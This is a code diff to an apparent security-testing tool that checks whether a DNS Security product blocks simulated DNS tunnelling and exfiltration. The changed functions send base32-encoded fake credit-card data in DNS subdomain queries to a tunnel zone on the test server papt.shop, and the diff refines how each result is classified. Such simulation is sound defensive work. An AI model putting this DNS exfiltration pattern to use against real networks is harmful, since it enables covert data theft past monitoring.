@@ -93,7 +93,8 @@ async def dns_tunnel_real(runner: TestRunner) -> dict:
         # Base32 encode and split into 63-char labels (DNS label limit)
         encoded = base64.b32encode(payload).decode().lower().rstrip("=")
         labels = [encoded[j:j+40] for j in range(0, min(len(encoded), 80), 40)]
-        query_domain = ".".join(labels) + f".{session_id[:8]}.{TUNNEL_ZONE}"
+        # Use FULL session_id in the query so server and _check_arrival match
+        query_domain = ".".join(labels) + f".{session_id}.{TUNNEL_ZONE}"
         query_domain = query_domain[:253]  # DNS name limit
 
         result = _dns_query(query_domain, timeout=5.0)
@@ -115,21 +116,35 @@ async def dns_tunnel_real(runner: TestRunner) -> dict:
     # Authoritative check: did any tunnel data arrive at the server?
     arrived = await _check_arrival(runner, session_id, since)
 
-    if arrived:
+    if arrived is True:
         status = "NOT_BLOCKED"
         details = (
             f"❌ DNS tunnel traffic ARRIVED at papt.shop (session: {session_id}). "
             f"Sent {len(payloads)} encoded queries to {TUNNEL_ZONE}. "
-            "DNS Security did not detect the base32 tunnel pattern. "
-            "Ensure Advanced DNS Security subscription is active."
+            "DNS Security did not detect the base32 tunnel pattern."
         )
-    else:
-        status = "BLOCKED"
-        details = (
-            f"✅ DNS tunnel BLOCKED — no tunnel traffic reached PAPT server. "
-            f"Sent {len(payloads)} iodine-style queries to {TUNNEL_ZONE}. "
-            "DNS Security detected and blocked the base32-encoded subdomain tunneling pattern."
+    elif arrived is False:
+        # Also check if queries resolved to PAPT server IP (confirms they reached it)
+        got_papt_response = any(
+            "51.16.31.120" in str(q.get("ips", []))
+            for q in sent_queries
         )
+        if got_papt_response:
+            status = "NOT_BLOCKED"
+            details = (
+                f"❌ DNS tunnel reached PAPT server — PAPT server IP in responses confirms queries arrived. "
+                "DNS Security did not detect tunneling."
+            )
+        else:
+            status = "BLOCKED"
+            details = (
+                f"✅ DNS tunnel BLOCKED — no traffic reached PAPT server. "
+                f"Sent {len(payloads)} iodine-style queries to {TUNNEL_ZONE}. "
+                "DNS Security detected the base32-encoded subdomain tunneling pattern."
+            )
+    else:  # None — PAPT server unreachable
+        status = "UNKNOWN"
+        details = "PAPT server unreachable — cannot verify if tunnel was blocked."
 
     return {
         "verdict": status,
@@ -171,17 +186,24 @@ async def dns_exfil_subdomain(runner: TestRunner) -> dict:
     fake_data = f"CC=4532015112830366&EXP=12/26&CVV=123&SESSION={session_id}"
     encoded = base64.b32encode(fake_data.encode()).decode().lower().rstrip("=")
     # Send as DNS query (data exfiltration via DNS labels)
-    exfil_domain = f"{encoded[:40]}.{session_id[:8]}.{TUNNEL_ZONE}"[:253]
+    exfil_domain = f"{encoded[:40]}.{session_id}.{TUNNEL_ZONE}"[:253]
 
     result = _dns_query(exfil_domain, timeout=5.0)
     duration = int((time.monotonic() - start) * 1000)
 
     arrived = await _check_arrival(runner, session_id, since)
 
-    if arrived:
-        verdict, details = "NOT_BLOCKED", f"❌ DNS exfil reached PAPT server — DNS Security missed it (session: {session_id})"
+    # 51.16.31.120 is the PAPT server itself responding — that means NOT blocked
+    papt_server_ip = cfg.load().get("papt_server", "papt.shop")
+    is_papt_response = any(ip == "51.16.31.120" for ip in (result.get("ips") or []))
+
+    if arrived or is_papt_response:
+        verdict, details = "NOT_BLOCKED", (
+            f"❌ DNS exfil reached PAPT server — DNS Security missed it. "
+            f"Server responded with its own IP {result.get('ips',[])} confirming the query arrived."
+        )
     elif result["ips"] and not result["error"]:
-        verdict, details = "NOT_BLOCKED", f"⚠️ DNS query resolved to {result['ips']} — check if this is a sinkhole IP"
+        verdict, details = "NOT_BLOCKED", f"DNS query resolved to {result['ips']} — check if this is a sinkhole IP"
     else:
         verdict, details = "LIKELY_BLOCKED", (
             f"🟣 DNS exfiltration likely blocked — NXDOMAIN or no arrival at PAPT server. "
